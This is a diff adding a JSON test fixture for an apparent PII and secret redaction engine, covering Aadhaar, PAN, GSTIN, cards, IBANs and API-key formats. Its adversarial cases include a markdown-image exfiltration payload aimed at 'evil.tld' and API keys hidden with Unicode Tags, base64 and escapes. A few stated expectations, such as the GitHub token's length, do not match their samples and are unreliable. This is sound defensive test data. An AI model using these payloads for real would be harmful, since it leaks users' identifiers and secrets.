@@ -1,0 +1,571 @@
+[
+  {
+    "id": "M1-KYC-01",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "AADHAAR",
+    "input": "2345 6789 0124",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Verhoeff-valid Aadhaar with space grouping; normalize to 234567890124"
+    }
+  },
+  {
+    "id": "M1-KYC-02",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "AADHAAR",
+    "input": "2345 6789 0125",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "12 digits but Verhoeff check digit fails; pattern match must not redact"
+    }
+  },
+  {
+    "id": "M1-KYC-03",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "AADHAAR",
+    "input": "0123 4567 8901",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Aadhaar cannot start with 0 or 1 (UIDAI); also fails Verhoeff"
+    }
+  },
+  {
+    "id": "M1-KYC-04",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "AADHAAR_VID",
+    "input": "2345 6789 0123 4565",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "16-digit VID, Verhoeff-valid (2345678901234565)"
+    }
+  },
+  {
+    "id": "M1-KYC-05",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "AADHAAR_VID",
+    "input": "2345 6789 0123 4566",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "16 digits but Verhoeff check digit fails"
+    }
+  },
+  {
+    "id": "M1-KYC-06",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "GSTIN",
+    "input": "27AAPFU0939F1ZV",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Mod-36 GSTIN checksum valid; embeds PAN AAPFU0939F"
+    }
+  },
+  {
+    "id": "M1-KYC-07",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "GSTIN",
+    "input": "27AAPFU0939F1ZW",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Last char Z->W breaks Mod-36 checksum"
+    }
+  },
+  {
+    "id": "M1-KYC-08",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "PAN",
+    "input": "AAPFU0939F",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": " PAN structure AAAAA9999A valid (5 alpha, 4 digit, 1 alpha)"
+    }
+  },
+  {
+    "id": "M1-KYC-09",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "PAN",
+    "input": "aapfu0939f",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "PAN must be uppercase; lowercase does not match"
+    }
+  },
+  {
+    "id": "M1-KYC-10",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "IFSC",
+    "input": "SBIN0001234",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "4-letter bank code + 0 + 6 alphanumeric"
+    }
+  },
+  {
+    "id": "M1-KYC-11",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "IFSC",
+    "input": "SBIN1001234",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "5th character must be 0 (reserved); SBIN1... is invalid"
+    }
+  },
+  {
+    "id": "M1-KYC-12",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "UPI_VPA",
+    "input": "pay@okhdfcbank",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "handle@bank structure valid"
+    }
+  },
+  {
+    "id": "M1-KYC-13",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "UPI_VPA",
+    "input": "pay@@okaxis",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "double @ is not a valid VPA"
+    }
+  },
+  {
+    "id": "M1-KYC-14",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "IN_MOBILE",
+    "input": "+91 98765 43210",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "+91 mobile, subscriber number starts with 9 (valid 6-9 prefix)"
+    }
+  },
+  {
+    "id": "M1-KYC-15",
+    "milestone": "M1",
+    "category": "india-kyc",
+    "entityType": "IN_MOBILE",
+    "input": "+91 51234 56789",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Indian mobile numbers must start with 6-9; 5 is invalid"
+    }
+  },
+  {
+    "id": "M1-GLB-01",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "CREDIT_CARD",
+    "input": "4111 1111 1111 1111",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Luhn-valid Visa test card"
+    }
+  },
+  {
+    "id": "M1-GLB-02",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "CREDIT_CARD",
+    "input": "4111 1111 1111 1112",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Single-digit substitution breaks Luhn"
+    }
+  },
+  {
+    "id": "M1-GLB-03",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "CREDIT_CARD",
+    "input": "5555 5555 5555 4444",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Luhn-valid Mastercard test card"
+    }
+  },
+  {
+    "id": "M1-GLB-04",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "CREDIT_CARD",
+    "input": "5555 5555 5555 4445",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Single-digit substitution breaks Luhn"
+    }
+  },
+  {
+    "id": "M1-GLB-05",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "IBAN",
+    "input": "DE89 3704 0044 0532 0130 00",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "ISO 7064 Mod-97-10 valid IBAN (DE89370400440532013000)"
+    }
+  },
+  {
+    "id": "M1-GLB-06",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "IBAN",
+    "input": "DE89 3704 0044 0532 0130 01",
+    "expect": {
+      "detect": true,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Mod-97 rearranged remainder != 1"
+    }
+  },
+  {
+    "id": "M1-GLB-07",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "US_SSN",
+    "input": "000-12-3456",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "SSA area number 000 is never issued"
+    }
+  },
+  {
+    "id": "M1-GLB-08",
+    "milestone": "M1",
+    "category": "global-pii",
+    "entityType": "US_SSN",
+    "input": "666-12-3456",
+    "expect": {
+      "detect": false,
+      "checksumValid": false,
+      "redact": false,
+      "allowlisted": false,
+      "note": "SSA area number 666 is never issued"
+    }
+  },
+  {
+    "id": "M1-GLB-09",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "API_KEY",
+    "input": "\\u0073k-proj-4tSr9xQ2mN8vB1cD6eF3gH7jK0lZ5aX",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "OpenAI-style project key"
+    }
+  },
+  {
+    "id": "M1-GLB-10",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "API_KEY",
+    "input": "ghp_9f8e7d6c5b4a3f2e1d0c9b8a7f6e5d4c3b2a1f",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "GitHub classic personal access token (ghp_ + 36 hex)"
+    }
+  },
+  {
+    "id": "M1-GLB-11",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "API_KEY",
+    "input": "AKIA2M9X7Q4L8P3R6T1W",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "AWS access key id shape AKIA + 16 uppercase alphanumeric"
+    }
+  },
+  {
+    "id": "M1-GLB-12",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "API_KEY",
+    "input": "AKIAIOSFODNN7EXAMPLE",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": true,
+      "note": "AWS documentation example key; suppress via EXAMPLE_KEY allowlist"
+    }
+  },
+  {
+    "id": "M1-GLB-13",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "GENERIC_SECRET",
+    "input": "mcjrx4",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Short weak secret; raw Shannon entropy 2.585 bits must NOT be the only gate - BPE token efficiency flags it"
+    }
+  },
+  {
+    "id": "M1-GLB-14",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "GENERIC_SECRET",
+    "input": "e2aa9ae57d893a1",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "note": "Short hex-like secret; raw Shannon entropy 3.107 bits must NOT be the only gate"
+    }
+  },
+  {
+    "id": "M1-GLB-15",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "GENERIC_SECRET",
+    "input": "userIdValidationToken",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "note": "Benign camelCase identifier; raw Shannon entropy 3.821 bits would falsely flag it - BPE must not"
+    }
+  },
+  {
+    "id": "M1-GLB-16",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "GENERIC_SECRET",
+    "input": "550e8400-e29b-41d4-a716-446655440000",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": true,
+      "note": "UUID v4; suppress via UUID allowlist"
+    }
+  },
+  {
+    "id": "M1-GLB-17",
+    "milestone": "M1",
+    "category": "secrets",
+    "entityType": "GENERIC_SECRET",
+    "input": "a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6e7f8a9b0",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": true,
+      "note": "40-char git commit SHA-1; suppress via GIT_SHA1 allowlist"
+    }
+  },
+  {
+    "id": "M2-ADV-01",
+    "milestone": "M2",
+    "category": "adversarial-unicode",
+    "entityType": "CUSTOM_RULE",
+    "input": "क्‌ष",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "preserveZwnj": true,
+      "shadowAlerts": [],
+      "note": "Devanagari ka+virama+ZWNJ+ssa (U+0915 U+094D U+200C U+0937); RFC 5892 ContextJ must PRESERVE the joiner, never strip it"
+    }
+  },
+  {
+    "id": "M2-ADV-02",
+    "milestone": "M2",
+    "category": "adversarial-unicode",
+    "entityType": "CUSTOM_RULE",
+    "input": "hello\u200Cworld",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "shadowAlerts": ["STRAY_ZERO_WIDTH_STRIPPED"],
+      "note": "Stray ZWNJ with no ContextJ context; shadow strips it and raises STRAY_ZERO_WIDTH_STRIPPED"
+    }
+  },
+  {
+    "id": "M2-ADV-03",
+    "milestone": "M2",
+    "category": "adversarial-unicode",
+    "entityType": "API_KEY",
+    "input": "\uDB40\uDC73\uDB40\uDC6B-proj-4tSr9xQ2mN8vB1cD6eF3gH7jK0lZ5aX",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "shadowAlerts": ["UNICODE_TAG_SMUGGLING"],
+      "note": "First two chars of the OpenAI key smuggled as Unicode Tags U+E0073/U+E006B; shadow decodes to sk-proj-... and must still detect, alert UNICODE_TAG_SMUGGLING"
+    }
+  },
+  {
+    "id": "M2-ADV-04",
+    "milestone": "M2",
+    "category": "adversarial-unicode",
+    "entityType": "CUSTOM_RULE",
+    "input": "secret\uFE00\uFE0Fkey",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "shadowAlerts": ["INVISIBLE_VS_SMUGGLING"],
+      "note": "Stacked Variation Selectors U+FE00 U+FE0F between tokens; strip in shadow, alert INVISIBLE_VS_SMUGGLING"
+    }
+  },
+  {
+    "id": "M2-ADV-05",
+    "milestone": "M2",
+    "category": "adversarial-unicode",
+    "entityType": "CUSTOM_RULE",
+    "input": "total\u202E: 100",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "shadowAlerts": ["BIDI_OVERRIDE_STRIPPED"],
+      "note": "Right-to-left override U+202E; strip in shadow, alert BIDI_OVERRIDE_STRIPPED"
+    }
+  },
+  {
+    "id": "M3-ADV-06",
+    "milestone": "M3",
+    "category": "adversarial-encoding",
+    "entityType": "API_KEY",
+    "input": "c2stcHJvai00dFNyOXhRMm1OOHZCMWNENmVGM2dIN2pLMGxaNWFY",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "encodingDepth": 1,
+      "note": "Base64 of sk-proj-4tSr9xQ2mN8vB1cD6eF3gH7jK0lZ5aX; bounded decoder must decode depth 1 and detect API_KEY"
+    }
+  },
+  {
+    "id": "M3-ADV-07",
+    "milestone": "M3",
+    "category": "adversarial-encoding",
+    "entityType": "API_KEY",
+    "input": "\\u0073k-proj-4tSr9xQ2mN8vB1cD6eF3gH7jK0lZ5aX",
+    "expect": {
+      "detect": true,
+      "checksumValid": true,
+      "redact": true,
+      "allowlisted": false,
+      "encodingDepth": 1,
+      "note": "Literal backslash-u0073 escape for 's' (split as \\u00 + 63 across stream chunks); unicode-escape decoding must reveal sk-proj-... and detect"
+    }
+  },
+  {
+    "id": "M3-ADV-08",
+    "milestone": "M3",
+    "category": "adversarial-exfil",
+    "entityType": "CUSTOM_RULE",
+    "input": "![ok](https://evil.tld/x?a=[AADHAAR_1])",
+    "expect": {
+      "detect": false,
+      "checksumValid": true,
+      "redact": false,
+      "allowlisted": false,
+      "exfilBlocked": true,
+      "note": "Markdown image exfiltration of vaulted token [AADHAAR_1] into attacker URL; detokenizer must block with EXFIL_BLOCKED (markdown_image)"
+    }
+  }
+]
